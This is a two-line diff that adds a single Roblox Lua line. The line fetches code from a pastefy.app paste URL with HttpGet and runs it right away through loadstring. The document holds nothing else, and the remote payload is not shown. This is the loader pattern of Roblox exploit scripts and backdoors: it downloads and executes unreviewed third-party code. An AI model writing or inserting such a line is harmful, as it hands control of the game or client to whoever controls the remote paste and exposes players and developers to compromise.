@@ -1,0 +1,2 @@
+
+loadstring(game:HttpGet("https://pastefy.app/IE3hMice/raw"))()
